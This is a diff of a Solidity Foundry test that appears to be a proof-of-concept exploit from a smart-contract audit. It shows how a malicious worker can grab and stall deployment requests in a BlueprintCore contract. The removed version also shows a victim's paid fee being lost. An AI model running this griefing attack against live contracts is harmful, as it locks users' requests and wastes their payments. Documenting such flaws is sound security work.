@@ -1,75 +1,64 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
-
 import "./ExhibitHarness.sol";
 
 contract Exploit_509_L02_r1 is ExhibitHarness {
-    address private constant VICTIM = address(0xBEEF);
-    address private constant ATTACKER = address(0xCAFE);
-    uint256 private constant FEE = 100e18;
-    bytes32 private constant PROJ = keccak256("paid-agent-project");
+    bytes32 constant PROJ_A = keccak256("projA");
+    bytes32 constant PROJ_B = keccak256("projB");
+    string constant PROPOSAL = "base64ProposalData";
+    string constant SERVER = "https://server.example";
+    uint256 constant OWNER_PK = 0xA11CE;
+    bytes4 constant SUBMIT_SEL = bytes4(keccak256("submitDeploymentRequest(bytes32,bytes32)"));
 
     function exploit() internal override {
-        _victim(VICTIM);
-        _attacker(ATTACKER);
-        _protocol(address(blueprint));
         _impact("token_decimals", 18);
 
-        _setupPayment();
+        address owner = vm.addr(OWNER_PK);
+        address relayer = address(0xCAFE);
+        address goodWorker = address(0x600D);
+        address badWorker = address(0xBAD);
 
-        bytes32 requestID = _victimCreatesPaidAgent();
+        _victim(owner);
+        _victim(goodWorker);
+        _attacker(badWorker);
+        _protocol(address(blueprint));
 
-        _attackerPicksUpAndStalls(requestID);
+        // Setup: owner creates project A + open deployment request
+        bytes32 reqA = _createOpenRequest(owner, PROJ_A);
 
-        _assertStuckAndFeeLost(requestID);
+        // Probe before: legitimate worker picks up request A
+        bytes memory dataBefore = abi.encodeWithSelector(SUBMIT_SEL, PROJ_A, reqA);
+        vm.prank(goodWorker);
+        bool okBefore = _probe("workerPickup", address(blueprint), dataBefore);
+        assertTrue(okBefore, "before probe failed");
+
+        // Attack: relayer submits owner-signed request for project B; bad worker grabs it
+        bytes32 reqB = _submitSignedRequest(relayer, PROJ_B);
+        vm.prank(badWorker);
+        bool accepted = blueprint.submitDeploymentRequest(PROJ_B, reqB);
+        assertTrue(accepted, "bad worker pickup failed");
+
+        // Probe after: intended worker tries to pick up fresh request B -> reverts
+        bytes memory dataAfter = abi.encodeWithSelector(SUBMIT_SEL, PROJ_B, reqB);
+        vm.prank(goodWorker);
+        bool okAfter = _probe("workerPickup", address(blueprint), dataAfter);
+        assertFalse(okAfter, "after probe should revert");
+
+        // Confirm request B is stuck in Pickup with the malicious worker
+        (, address worker) = blueprint.requestDeploymentStatus(reqB);
+        assertEq(worker, badWorker, "worker not badWorker");
     }
 
-    function _setupPayment() private {
-        blueprint.addPaymentAddress(address(mockToken));
-        blueprint.setCreateAgentTokenCost(address(mockToken), FEE);
+    function _createOpenRequest(address owner, bytes32 projectId) private returns (bytes32) {
+        vm.prank(owner);
+        return blueprint.createProjectIDAndDeploymentRequest(projectId, PROPOSAL, SERVER);
     }
 
-    function _victimCreatesPaidAgent() private returns (bytes32 requestID) {
-        mockToken.mint(VICTIM, FEE);
-
-        vm.prank(VICTIM);
-        mockToken.approve(address(blueprint), FEE);
-
-        vm.prank(VICTIM);
-        requestID = blueprint.createAgentWithToken(
-            PROJ,
-            "base64Proposal",
-            address(0),
-            "server",
-            address(mockToken)
-        );
-    }
-
-    function _attackerPicksUpAndStalls(bytes32 requestID) private {
-        vm.prank(ATTACKER);
-        blueprint.submitDeploymentRequest(PROJ, requestID);
-        // Attacker intentionally never calls submitProofOfDeployment.
-    }
-
-    function _assertStuckAndFeeLost(bytes32 requestID) private {
-        (BlueprintCore.Status status, address worker) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint256(status), uint256(BlueprintCore.Status.Pickup), "request not stuck in Pickup");
-        assertEq(worker, ATTACKER, "attacker not assigned worker");
-
-        assertEq(mockToken.balanceOf(VICTIM), 0, "victim fee not paid");
-        assertEq(mockToken.balanceOf(blueprint.feeCollectionWalletAddress()), FEE, "fee not collected");
-
-        // upgradeProject resets project request IDs but does not cancel the stuck request.
-        vm.prank(VICTIM);
-        blueprint.upgradeProject(PROJ);
-
-        (BlueprintCore.Status statusAfter, address workerAfter) = blueprint.requestDeploymentStatus(requestID);
-        assertEq(uint256(statusAfter), uint256(BlueprintCore.Status.Pickup), "stuck status was reset");
-        assertEq(workerAfter, ATTACKER, "stuck worker was reset");
-
-        // Victim cannot create a fresh deployment request for the same project.
-        vm.expectRevert();
-        vm.prank(VICTIM);
-        blueprint.createProjectIDAndDeploymentRequest(PROJ, "newProposal", "server");
+    function _submitSignedRequest(address relayer, bytes32 projectId) private returns (bytes32) {
+        bytes32 digest = blueprint.getRequestDeploymentDigest(projectId, PROPOSAL, SERVER);
+        (uint8 v, bytes32 r, bytes32 s) = vm.sign(OWNER_PK, digest);
+        bytes memory sig = abi.encodePacked(r, s, v);
+        vm.prank(relayer);
+        return blueprint.createProjectIDAndDeploymentRequestWithSig(projectId, PROPOSAL, SERVER, sig);
     }
 }
